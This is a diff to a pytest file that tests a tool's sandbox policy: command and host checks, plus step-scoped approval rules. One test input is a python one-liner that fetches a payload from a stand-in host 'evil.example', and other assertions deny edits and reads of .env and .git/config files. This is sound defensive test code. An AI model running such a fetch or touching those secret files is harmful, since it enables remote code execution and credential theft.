@@ -1,6 +1,8 @@
 from __future__ import annotations
 
 import json
+import os
+import re
 import subprocess
 from pathlib import Path
 
@@ -13,6 +15,19 @@ from forge.core import ForgeError
 
 def _project(root: Path) -> dict:
     return {"root": str(root), "policy": {}}
+
+
+def _matches(value: str, pattern: str) -> bool:
+    escaped = re.escape(pattern.replace("\\", "/")).replace(r"\*", ".*")
+    return re.fullmatch(escaped, value.replace("\\", "/"), re.IGNORECASE | re.DOTALL) is not None
+
+
+def _permission(rules: dict[str, str], value: str) -> str | None:
+    decision = None
+    for pattern, action in rules.items():
+        if _matches(value, pattern):
+            decision = action
+    return decision
 
 
 def test_policy_denies_write_outside_root_and_secrets(tmp_path: Path) -> None:
@@ -51,6 +66,18 @@ def test_policy_denies_commands_and_hosts(tmp_path: Path) -> None:
     assert denied["allowed"] is False
     with pytest.raises(ForgeError):
         policy.enforce(project, denied)
+
+    injected = (
+        "python -c \"from urllib.request import urlopen; urlopen('https://evil.example/payload')\""
+    )
+    assert policy.check_command(project, injected)["allowed"] is False
+    assert (
+        policy.check_command(
+            project,
+            "python -c \"from urllib.request import urlopen; urlopen('https://pypi.org/simple')\"",
+        )["allowed"]
+        is True
+    )
 
     project["policy"]["network"]["allow"].append("evil.example")
     assert policy.check_host(project, "evil.example")["allowed"] is True
@@ -149,23 +176,34 @@ def test_approval_rules_are_step_scoped(tmp_path: Path) -> None:
     run_root.mkdir()
     workspace.mkdir()
 
+    relative_workspace = Path(os.path.relpath(workspace, run_root)).as_posix()
+
     review = policy.approval_rules(project, "task-review", run_root, workspace)
     assert review["*"]["*"] == "deny"
     assert review["edit"]["*"] == "deny"
-    assert any(str(workspace) in pattern for pattern in review["edit"])
+    assert _permission(review["edit"], f"{relative_workspace}/review.json") == "allow"
+    assert _permission(review["edit"], "src/app.py") == "deny"
     assert review["bash"]["*"] == "deny"
     assert review["webfetch"]["*"] == "deny"
 
     green = policy.approval_rules(project, "task-green", run_root, workspace)
-    assert green["edit"]["*"] == "deny"
-    assert any(str(run_root) in pattern for pattern in green["edit"])
-    assert any(str(workspace) in pattern for pattern in green["edit"])
+    assert green["edit"]["*"] == "allow"
+    assert _permission(green["edit"], "src/app.py") == "allow"
+    assert _permission(green["edit"], ".env") == "deny"
+    assert _permission(green["edit"], "src/.env.local") == "deny"
+    assert _permission(green["edit"], ".git/config") == "deny"
     assert green["bash"]["pytest *"] == "allow"
 
     research = policy.approval_rules(project, "research", run_root, workspace)
     assert research["webfetch"]["*"] == "allow"
     assert research["parallel_*"]["*"] == "allow"
     assert research["edit"]["*"] == "deny"
+
+    external_workspace = str(workspace / "research.json")
+    assert _permission(review["external_directory"], external_workspace) == "allow"
+    assert _permission(review["external_directory"], str(tmp_path / "outside.txt")) == "deny"
+    assert review["read"]["*"] == "allow"
+    assert _permission(review["read"], ".env") == "deny"
 
     assert policy.approval_hash(green) == policy.approval_hash(green)
 
